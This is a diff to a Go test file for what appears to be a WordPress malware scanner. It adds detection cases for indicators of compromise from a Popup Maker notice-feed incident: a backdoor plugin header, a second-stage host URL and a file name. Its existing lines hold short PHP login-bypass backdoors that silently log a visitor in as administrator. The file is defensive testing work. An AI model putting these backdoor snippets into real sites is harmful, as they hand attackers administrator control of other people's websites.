@@ -52,6 +52,14 @@ func TestContentPatterns(t *testing.T) {
 		{"<?php if (isset($_COOKIE['wp_dev'])) { wp_set_current_user(1); wp_set_auth_cookie(1, true); wp_redirect(admin_url()); exit; }", []string{"login-bypass"}},
 		{"<?php if ($_REQUEST['k'] == 'x') { $u = get_users(['role' => 'administrator'])[0]; wp_set_auth_cookie($u->ID); }", []string{"login-bypass"}},
 		{"<?php if (!empty($_POST['go'])) { $u = get_user_by('login', 'admin'); wp_set_auth_cookie($u->ID, true); }", []string{"login-bypass"}},
+		// Popup Maker's notice feed compromise (December 2026): the backdoor
+		// plugin's header and the second stage's host.
+		{"<?php\n/**\n * Plugin Name: WP Uploads Manager\n * Version: 1.0\n */", []string{"known-ioc"}},
+		{"<?php $u = 'https://cdn.wpopupmakerr.com/a.js';", []string{"known-ioc"}},
+		{"<?php // see wp-felody.php", []string{"known-ioc"}},
+		// Popup Maker itself, and a plugin with a similar name.
+		{"<?php $r = wp_remote_get('https://wppopupmaker.com/wp-content/uploads/plugin-notices.json');", nil},
+		{"<?php\n/**\n * Plugin Name: WP Uploads Manager Pro Media Folders\n */", nil},
 
 		// What plugins and themes do every day.
 		// Login plugins: a magic link checks a token, user switching a
